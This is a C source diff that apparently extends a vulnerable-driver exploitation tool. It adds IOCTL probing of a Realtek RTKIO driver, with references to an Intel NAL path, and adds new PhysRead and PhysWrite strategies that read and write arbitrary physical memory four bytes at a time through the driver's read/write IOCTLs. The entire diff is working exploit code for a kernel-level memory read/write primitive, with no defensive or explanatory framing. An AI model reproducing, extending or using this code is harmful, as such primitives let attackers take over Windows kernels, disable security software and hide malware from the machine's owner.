@@ -870,6 +870,38 @@ static void ProbeDriverIoctls(void)
                     fn, ioctl, ok?L"OK":L"FAIL", e, ret, *(ULONG64*)outBuf);
             }
         }
+        /* Test GetPhysLong (fn=0x802) with EXACT buffer sizes */
+        {
+            ULONG_PTR testAddr = 0x1000;
+            ULONG testVal = 0;
+            SetLastError(0);
+            BOOL ok = DeviceIoControl(g_hDev, 0x80002008, &testAddr,8, &testVal,4, &ret, NULL);
+            LogInfo(L"  GetPhysLong(8in,4out): %s err=%lu ret=%lu val=%08X",
+                ok?L"OK":L"FAIL", GetLastError(), ret, testVal);
+            /* Try with exact 4-byte input (ULONG address) */
+            ULONG testAddr32 = 0x1000;
+            testVal = 0;
+            SetLastError(0);
+            ok = DeviceIoControl(g_hDev, 0x80002008, &testAddr32,4, &testVal,4, &ret, NULL);
+            LogInfo(L"  GetPhysLong(4in,4out): %s err=%lu ret=%lu val=%08X",
+                ok?L"OK":L"FAIL", GetLastError(), ret, testVal);
+        }
+        /* Test MAP (fn=0x800) with exact output sizes */
+        {
+            ULONG_PTR mapIn[2] = { 0x1000, 0x1000 };
+            ULONG_PTR mapOut[2] = {0};
+            SetLastError(0);
+            BOOL ok = DeviceIoControl(g_hDev, 0x80002000, mapIn,16, mapOut,16, &ret, NULL);
+            LogInfo(L"  MAP(16in,16out): %s err=%lu ret=%lu out=%llX",
+                ok?L"OK":L"FAIL", GetLastError(), ret, mapOut[0]);
+            /* Try with section handle from fn=0x806 prepended */
+            ULONG_PTR mapIn3[3] = { 0x680, 0x1000, 0x1000 };
+            ULONG_PTR mapOut3[3] = {0};
+            SetLastError(0);
+            ok = DeviceIoControl(g_hDev, 0x80002000, mapIn3,24, mapOut3,24, &ret, NULL);
+            LogInfo(L"  MAP(hSec=680,24in,24out): %s err=%lu ret=%lu out=%llX",
+                ok?L"OK":L"FAIL", GetLastError(), ret, mapOut3[0]);
+        }
     }
     else if (g_VulnType == VULN_NAL) {
         LogInfo(L"NAL IOCTL probe (0x8086, func 0x800-0x808, METHOD_NEITHER):");
@@ -976,6 +1008,28 @@ static BOOL PhysRead(ULONG_PTR pa, PVOID buf, ULONG sz)
                 __except(EXCEPTION_EXECUTE_HANDLER) { return FALSE; }
                 RTKIO_MAP_IO24 uio={alignPA,mapSz,io24.MappedVA};
                 DeviceIoControl(g_hDev,IOCTL_RTKIO_UNMAP,&uio,sizeof(uio),NULL,0,&ret,NULL);
+                return TRUE;
+            } else if (g_RtkioMapIoctl == 7) {
+                BYTE *dst = (BYTE*)buf;
+                for (ULONG done = 0; done < sz; ) {
+                    ULONG_PTR a = pa + done;
+                    ULONG v = 0;
+                    if (!DeviceIoControl(g_hDev, IOCTL_RTKIO_READ, &a,sizeof(a), &v,sizeof(v), &ret, NULL)) return FALSE;
+                    ULONG c = ((sz-done)<4)?(sz-done):4;
+                    RtlCopyMemory(dst+done, &v, c);
+                    done += c;
+                }
+                return TRUE;
+            } else if (g_RtkioMapIoctl == 8) {
+                BYTE *dst = (BYTE*)buf;
+                for (ULONG done = 0; done < sz; ) {
+                    ULONG a = (ULONG)(pa + done);
+                    ULONG v = 0;
+                    if (!DeviceIoControl(g_hDev, IOCTL_RTKIO_READ, &a,sizeof(a), &v,sizeof(v), &ret, NULL)) return FALSE;
+                    ULONG c = ((sz-done)<4)?(sz-done):4;
+                    RtlCopyMemory(dst+done, &v, c);
+                    done += c;
+                }
                 return TRUE;
             }
         }
@@ -1097,6 +1151,69 @@ static BOOL PhysRead(ULONG_PTR pa, PVOID buf, ULONG sz)
                 DeviceIoControl(g_hDev,IOCTL_RTKIO_UNMAP,&uio,sizeof(uio),NULL,0,&ret,NULL);
                 if(g_PhysDbg) { LogOk(L"RTKIO io24 read OK PA=%llX", (ULONG64)pa); g_PhysDbg=FALSE; }
                 g_RtkioMapIoctl = 6; g_RtkioWorkingIoctl = IOCTL_RTKIO_MAP; return TRUE;
+            }
+        }
+        /* Strategy 7: GetPhysLong (fn=0x802) — read 4 bytes at a time */
+        {
+            ULONG_PTR addr = pa;
+            ULONG val = 0;
+            SetLastError(0);
+            ioc = DeviceIoControl(g_hDev, IOCTL_RTKIO_READ, &addr,sizeof(addr), &val,sizeof(val), &ret, NULL);
+            e1 = GetLastError();
+            if (g_PhysDbg) LogInfo(L"RTKIO GetPhysLong(8in,4out): %s err=%lu ret=%lu val=%08X",
+                ioc?L"OK":L"FAIL", e1, ret, val);
+            if (ioc) {
+                BYTE *dst = (BYTE*)buf;
+                ULONG done = 0;
+                BOOL ok = TRUE;
+                /* First 4 bytes already read */
+                ULONG chunk = (sz < 4) ? sz : 4;
+                RtlCopyMemory(dst, &val, chunk);
+                done += chunk;
+                while (done < sz) {
+                    addr = pa + done;
+                    val = 0;
+                    if (!DeviceIoControl(g_hDev, IOCTL_RTKIO_READ, &addr,sizeof(addr), &val,sizeof(val), &ret, NULL)) {
+                        ok = FALSE; break;
+                    }
+                    chunk = ((sz - done) < 4) ? (sz - done) : 4;
+                    RtlCopyMemory(dst + done, &val, chunk);
+                    done += chunk;
+                }
+                if (ok) {
+                    if(g_PhysDbg) { LogOk(L"RTKIO GetPhysLong read %lu bytes from PA=%llX", sz, (ULONG64)pa); g_PhysDbg=FALSE; }
+                    g_RtkioMapIoctl = 7; return TRUE;
+                }
+            }
+            /* Also try with 4-byte input (ULONG address) */
+            ULONG addr32 = (ULONG)pa;
+            val = 0;
+            SetLastError(0);
+            ioc = DeviceIoControl(g_hDev, IOCTL_RTKIO_READ, &addr32,sizeof(addr32), &val,sizeof(val), &ret, NULL);
+            e1 = GetLastError();
+            if (g_PhysDbg) LogInfo(L"RTKIO GetPhysLong(4in,4out): %s err=%lu ret=%lu val=%08X",
+                ioc?L"OK":L"FAIL", e1, ret, val);
+            if (ioc) {
+                BYTE *dst = (BYTE*)buf;
+                ULONG done = 0;
+                BOOL ok = TRUE;
+                ULONG chunk = (sz < 4) ? sz : 4;
+                RtlCopyMemory(dst, &val, chunk);
+                done += chunk;
+                while (done < sz) {
+                    addr32 = (ULONG)(pa + done);
+                    val = 0;
+                    if (!DeviceIoControl(g_hDev, IOCTL_RTKIO_READ, &addr32,sizeof(addr32), &val,sizeof(val), &ret, NULL)) {
+                        ok = FALSE; break;
+                    }
+                    chunk = ((sz - done) < 4) ? (sz - done) : 4;
+                    RtlCopyMemory(dst + done, &val, chunk);
+                    done += chunk;
+                }
+                if (ok) {
+                    if(g_PhysDbg) { LogOk(L"RTKIO GetPhysLong32 read %lu bytes from PA=%llX", sz, (ULONG64)pa); g_PhysDbg=FALSE; }
+                    g_RtkioMapIoctl = 8; return TRUE;
+                }
             }
         }
         if (g_PhysDbg) ProbeDriverIoctls();
@@ -1247,6 +1364,28 @@ static BOOL PhysWrite(ULONG_PTR pa, PVOID buf, ULONG sz)
             __except(EXCEPTION_EXECUTE_HANDLER) { return FALSE; }
             RTKIO_MAP_IO24 uio={alignPA,mapSz,io24.MappedVA};
             DeviceIoControl(g_hDev,IOCTL_RTKIO_UNMAP,&uio,sizeof(uio),NULL,0,&ret,NULL);
+            return TRUE;
+        }
+        if (g_RtkioMapIoctl == 7) {
+            BYTE *src = (BYTE*)buf;
+            for (ULONG done = 0; done < sz; ) {
+                ULONG c = ((sz-done)<4)?(sz-done):4;
+                struct { ULONG_PTR addr; ULONG val; } wr = { pa+done, 0 };
+                RtlCopyMemory(&wr.val, src+done, c);
+                if (!DeviceIoControl(g_hDev, IOCTL_RTKIO_WRITE, &wr,sizeof(wr), NULL,0, &ret, NULL)) return FALSE;
+                done += c;
+            }
+            return TRUE;
+        }
+        if (g_RtkioMapIoctl == 8) {
+            BYTE *src = (BYTE*)buf;
+            for (ULONG done = 0; done < sz; ) {
+                ULONG c = ((sz-done)<4)?(sz-done):4;
+                struct { ULONG addr; ULONG val; } wr = { (ULONG)(pa+done), 0 };
+                RtlCopyMemory(&wr.val, src+done, c);
+                if (!DeviceIoControl(g_hDev, IOCTL_RTKIO_WRITE, &wr,sizeof(wr), NULL,0, &ret, NULL)) return FALSE;
+                done += c;
+            }
             return TRUE;
         }
         RTKIO_MAP_IN in = { alignPA, mapSz };
